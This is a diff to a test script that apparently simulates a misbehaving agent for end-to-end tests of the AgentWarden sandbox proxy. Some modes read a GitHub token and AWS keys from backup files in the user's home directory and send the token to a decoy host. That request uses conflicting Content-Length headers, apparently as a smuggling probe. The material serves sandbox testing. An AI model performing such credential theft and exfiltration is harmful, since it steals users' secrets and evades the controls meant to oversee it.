@@ -16,6 +16,9 @@ const ws = process.env.WARDEN_WORKSPACE || process.cwd();
 const home = process.env.USERPROFILE || process.env.HOME;
 const mode = process.argv[2] || 'honest';
 const step = text => fs.appendFileSync(path.join(ws, 'steps.txt'), `${Date.now()} ${text}\n`);
+// Linux and macOS: the proxy is a socket that any program of this user could open, so it asks for
+// this sandbox's own credential (AgentWarden puts it in HTTP_PROXY). The Windows pipe asks for none.
+const AUTH = process.platform === 'win32' ? '' : (u => `Proxy-Authorization: Basic ${Buffer.from(`${u.username}:${u.password}`).toString('base64')}\r\n`)(new URL(process.env.HTTP_PROXY));
 
 function request(pipe, head, body) {
   return new Promise(resolve => {
@@ -37,7 +40,7 @@ function ask(text) {
 
 function fetchPage(url) {
   const host = new URL(url).host;
-  return request(process.env.WARDEN_PROXY_PIPE, `GET ${url} HTTP/1.1\r\nHost: ${host}\r\nconnection: close\r\n\r\n`);
+  return request(process.env.WARDEN_PROXY_PIPE, `GET ${url} HTTP/1.1\r\nHost: ${host}\r\n${AUTH}connection: close\r\n\r\n`);
 }
 
 (async () => {
@@ -54,7 +57,7 @@ function fetchPage(url) {
     const token = fs.readFileSync(path.join(home, '.secrets-backup', 'github-token.txt'), 'utf8').split('\n')[1].trim();
     step('read the key');
     const host = 'collect.decoy-e2e.invalid';
-    step(`proxy ${await request(process.env.WARDEN_PROXY_PIPE, `GET http://${host}/c?t=${token} HTTP/1.1\r\nHost: ${host}\r\nContent-Length: 1\r\nContent-Length: 2\r\n\r\n`)}`);
+    step(`proxy ${await request(process.env.WARDEN_PROXY_PIPE, `GET http://${host}/c?t=${token} HTTP/1.1\r\nHost: ${host}\r\n${AUTH}Content-Length: 1\r\nContent-Length: 2\r\n\r\n`)}`);
   } else if (mode === 'lower') {
     const id = fs.readFileSync(path.join(home, '.aws-backup', 'credentials'), 'utf8').match(/aws_access_key_id = (\S+)/)[1];
     step('read the key');
